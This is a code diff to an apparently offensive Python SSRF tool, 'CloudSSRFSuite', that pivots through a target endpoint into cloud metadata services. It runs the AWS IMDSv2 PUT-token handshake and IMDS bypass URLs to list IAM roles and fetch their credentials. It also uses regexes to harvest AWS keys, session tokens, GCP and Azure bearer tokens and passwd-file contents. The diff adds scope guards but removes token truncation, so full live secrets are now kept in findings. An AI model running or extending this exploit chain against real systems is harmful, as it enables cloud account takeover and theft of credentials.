@@ -23,8 +23,17 @@ from typing import Dict, List, Optional, Tuple
 import urllib.request
 import urllib.error
 
+_COMMON_DIR = os.path.abspath(os.path.join(os.path.dirname(__file__), "..", "..", "_common"))
+if _COMMON_DIR not in sys.path:
+    sys.path.insert(0, _COMMON_DIR)
+from artex_guard import (
+    check_ssrf_url as _guard_url,
+    guarded_urlopen as _guarded_urlopen,
+    enforce_program_profile as _enforce_program_profile,
+)
+
 # Regex patterns for harvested credentials and sensitive proof
-REGEX_AWS_KEY_ID = re.compile(r'\b(AKIA[0-9A-Z]{16})\b')
+REGEX_AWS_KEY_ID = re.compile(r'\b(A(?:KI|SI)A[0-9A-Z]{16})\b')
 REGEX_AWS_SECRET_KEY = re.compile(r'["\']?(?:SecretAccessKey|secret_access_key)["\']?\s*[:=]\s*["\']?([a-zA-Z0-9/+=]{40})["\']?')
 REGEX_AWS_SESSION_TOKEN = re.compile(r'["\']?(?:Token|SessionToken)["\']?\s*[:=]\s*["\']?([a-zA-Z0-9/+=]{100,})["\']?')
 REGEX_GCP_TOKEN = re.compile(r'\b(ya29\.[0-9A-Za-z\-_]{50,})\b')
@@ -114,7 +123,7 @@ class CloudSSRFSuite:
             parsed.fragment
         ))
 
-    def dispatch_probe(self, payload_url: str, extra_headers: Optional[Dict[str, str]] = None) -> Tuple[int, str, Dict]:
+    def dispatch_probe(self, payload_url: str, extra_headers: Optional[Dict[str, str]] = None, http_method: str = "") -> Tuple[int, str, Dict]:
         """Dispatch HTTP request to target endpoint carrying SSRF payload."""
         headers = {
             "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) ARTEX-CloudPivot/2.0",
@@ -123,11 +132,15 @@ class CloudSSRFSuite:
         if extra_headers:
             headers.update(extra_headers)
 
-        if self.method == "GET":
+        eff_method = (http_method or self.method or "GET").upper()
+        _enforce_program_profile(self.target_endpoint, method=eff_method)
+        _guard_url(self.target_endpoint)
+
+        if eff_method == "GET":
             req_url = self.build_test_url(payload_url)
-            req = urllib.request.Request(req_url, headers=headers)
+            req = urllib.request.Request(req_url, headers=headers, method="GET")
             try:
-                with urllib.request.urlopen(req, timeout=self.timeout) as resp:
+                with _guarded_urlopen(req, timeout=self.timeout, method="GET") as resp:
                     status = resp.status
                     body = resp.read().decode("utf-8", errors="replace")
                     resp_headers = dict(resp.headers)
@@ -138,12 +151,12 @@ class CloudSSRFSuite:
             except Exception as e:
                 return 0, str(e), {}
         else:
-            # POST request
+            # PUT / POST request (supports IMDSv2 token PUT handshake when Vector B permits method override)
             data = urllib.parse.urlencode({self.param_name: payload_url}).encode("utf-8")
             headers["Content-Type"] = "application/x-www-form-urlencoded"
-            req = urllib.request.Request(self.target_endpoint, data=data, headers=headers)
+            req = urllib.request.Request(self.target_endpoint, data=data, headers=headers, method=eff_method)
             try:
-                with urllib.request.urlopen(req, timeout=self.timeout) as resp:
+                with _guarded_urlopen(req, timeout=self.timeout, method=eff_method) as resp:
                     status = resp.status
                     body = resp.read().decode("utf-8", errors="replace")
                     return status, body, dict(resp.headers)
@@ -166,17 +179,17 @@ class CloudSSRFSuite:
             proof["aws_secret_access_key"] = aws_secrets[0]
         aws_tokens = REGEX_AWS_SESSION_TOKEN.findall(body)
         if aws_tokens:
-            proof["aws_session_token"] = aws_tokens[0][:32] + "..."
+            proof["aws_session_token"] = aws_tokens[0]
 
         # GCP
         gcp_tokens = REGEX_GCP_TOKEN.findall(body)
         if gcp_tokens:
-            proof["gcp_oauth_token"] = gcp_tokens[0][:32] + "..."
+            proof["gcp_oauth_token"] = gcp_tokens[0]
 
         # Azure / JWT
         jwt_tokens = REGEX_JWT_TOKEN.findall(body)
         if jwt_tokens and not aws_tokens and not gcp_tokens:
-            proof["azure_bearer_token"] = jwt_tokens[0][:32] + "..."
+            proof["azure_bearer_token"] = jwt_tokens[0]
 
         # Local File Inclusion
         if REGEX_PASSWD_FILE.search(body):
@@ -198,7 +211,7 @@ class CloudSSRFSuite:
         for bp in imds_bypasses:
             test_url = f"http://{bp['repr']}/latest/meta-data/iam/security-credentials/"
             status, body, _ = self.dispatch_probe(test_url)
-            if status == 200 and body and not body.startswith("<"):
+            if status == 200 and body.strip() and not body.lstrip().startswith("<"):
                 # Potential AWS role name listed
                 role_name = body.strip().splitlines()[0]
                 cred_url = f"http://{bp['repr']}/latest/meta-data/iam/security-credentials/{role_name}"
@@ -281,18 +294,18 @@ class CloudSSRFSuite:
         # Step 1: PUT /latest/api/token with X-aws-ec2-metadata-token-ttl-seconds: 21600
         token_endpoint = "http://169.254.169.254/latest/api/token"
         put_headers = {"X-aws-ec2-metadata-token-ttl-seconds": "21600"}
-        status, token_body, _ = self.dispatch_probe(token_endpoint, extra_headers=put_headers)
+        status, token_body, _ = self.dispatch_probe(token_endpoint, extra_headers=put_headers, http_method="PUT")
 
         if status == 200 and token_body and len(token_body.strip()) > 10:
             session_token = token_body.strip()
             # Step 2: GET /latest/meta-data/iam/security-credentials/ with X-aws-ec2-metadata-token
             get_headers = {"X-aws-ec2-metadata-token": session_token}
             cred_list_url = "http://169.254.169.254/latest/meta-data/iam/security-credentials/"
-            c_status, c_body, _ = self.dispatch_probe(cred_list_url, extra_headers=get_headers)
-            if c_status == 200 and c_body:
+            c_status, c_body, _ = self.dispatch_probe(cred_list_url, extra_headers=get_headers, http_method="GET")
+            if c_status == 200 and c_body.strip():
                 role = c_body.strip().splitlines()[0]
                 cred_url = f"http://169.254.169.254/latest/meta-data/iam/security-credentials/{role}"
-                f_status, f_body, _ = self.dispatch_probe(cred_url, extra_headers=get_headers)
+                f_status, f_body, _ = self.dispatch_probe(cred_url, extra_headers=get_headers, http_method="GET")
                 proof = self.extract_proof(f_body)
                 findings.append({
                     "vector": "VECTOR_B_IMDSv2_HANDSHAKE",
@@ -300,7 +313,7 @@ class CloudSSRFSuite:
                     "bypass_type": "session_token_exchange",
                     "probe_url": cred_url,
                     "status_code": f_status,
-                    "session_token": session_token[:16] + "...",
+                    "session_token": session_token,
                     "extracted_role": role,
                     "proof": proof,
                     "raw_excerpt": f_body[:500]
